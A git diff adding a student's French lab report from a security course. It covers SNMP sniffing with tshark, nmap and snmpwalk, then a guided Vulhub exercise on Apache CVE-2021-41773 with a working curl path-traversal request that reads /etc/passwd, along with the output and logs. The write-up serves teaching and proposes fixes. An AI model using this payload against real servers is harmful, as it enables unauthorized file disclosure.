@@ -446,3 +446,82 @@ Commande effectuee : `ip -o -4 addr show`
 | 172.22.0.1/24 | br-e2ad975197b2 |
 | 172.22.0.1 | br-60b6b4b1e71e |
 
+Commande effectuée : `sudo tshark -i br-60b6b4b1e71e -f 'net 172.22.0.0/24 and (tcp or udp port 161)' \
+-a duration:30 -w /tmp/tp2-reseau.pcapng` & sur un autre shell `sudo nmap -sS -p445 172.22.0.13` `snmpwalk -v2c -c public 172.22.0.14 1.3.6.1.2.1.1`
+
+<img width="1597" height="660" alt="image" src="https://github.com/user-attachments/assets/570f0dd0-6f9c-42ae-9669-1da5ec2ac4a4" />
+
+**qui sollicite quel port ?** Kali via `445/tcp ` Il y a un echange 3way handshake
+**qu'apprend un observateur qui n'a pas vu votre terminal ? ** On a les ports, protocoles et ip ainsi que la communauté public
+**Un secret plus long suffirait-il à corriger l'absence de chiffrement ?** Le protocole n'est pas chiffré
+**Avez-vous prouvé qu'un IDS a déclenché une alerte?** Non
+
+| Titre | Observations |
+| --- | --- |
+| Observation et preuve  | community `public` est en clair |
+| Condition d'accès  |  il faut avoir accès au PCAP ou pouvoir observer le trafic concerné |
+| Risque / information réellement accessible | intercepter ce secret snmtp |
+| Limite | La capture ne démontre ni des droits en écriture, ni une prise de contrôle |
+| Protection proposée | snmtpv3 |
+
+
+## Mission 3 : Une version, une CVE, une preuve
+
+_Base : Vulhub — Apache HTTP Server CVE-2021-41773. Même cible et test de lecture de fichier que
+dans le labo d'origine. Le test est guidé : vous devez expliquer ce qu'il démontre, pas inventer un
+exploit._
+
+### 1 Identifier : 
+`Apache httpd 2.4.49 ` avec une faille : 
+[CVE-2021-41773](https://www.cve.org/CVERecord?id=CVE-2021-41773) (critical): Path traversal and file disclosure vulnerability in Apache HTTP Server 2.4.49
+### 2. COmparer : 
+
+`curl -sS -o /dev/null -w '%{http_code}\n' http://127.0.0.1:8080/etc/passwd` => `404`
+
+`curl -sS --path-as-is \
+'http://127.0.0.1:8080/icons/.%2e/.%2e/.%2e/.%2e/etc/passwd'`
+
+```bash
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+_apt:x:100:65534::/nonexistent:/usr/sbin/nologin
+```
+### 3. Expliquer
+
+On observe que nous pouvons lire des fichiers du contenair meme via une requete web. `etc/passwd`
+`%2e` permet d'exploiter une faille de apache 2.49et n'est pas chiffré.
+
+### 4. Conclure :
+
+Cette faille donne acces a l'arborescence du contenair via l'utilisation `.%2e` et permet la lecture du fichier /etc/passwd. 
+Mettre a jour Apache il faudra
+
+```bash
+└─$ docker-compose -f apache-cve/docker-compose.yml logs --tail=30 apache
+
+acme-apache-cve  | AH00558: httpd: Could not reliably determine the server's fully qualified domain name, using 172.18.0.2. Set the 'ServerName' directive globally to suppress this message
+acme-apache-cve  | AH00558: httpd: Could not reliably determine the server's fully qualified domain name, using 172.18.0.2. Set the 'ServerName' directive globally to suppress this message
+acme-apache-cve  | [Mon Oct 26 14:11:20.653018 2026] [mpm_event:notice] [pid 1:tid 140392381908096] AH00489: Apache/2.4.49 (Unix) configured -- resuming normal operations
+acme-apache-cve  | [Mon Oct 26 14:11:20.654382 2026] [core:notice] [pid 1:tid 140392381908096] AH00094: Command line: 'httpd -D FOREGROUND'
+acme-apache-cve  | 172.18.0.1 - - [26/Oct/2026:14:16:56 +0000] "GET /etc/passwd HTTP/1.1" 404 196
+acme-apache-cve  | 172.18.0.1 - - [26/Oct/2026:14:17:48 +0000] "GET /icons/.%2E/.%2E/.%2E/.%2E/etc/passwd HTTP/1.1" 200 926
+                                                                                                                             
+
+```
+## Mission 3 : Une version, une CVE, une preuve
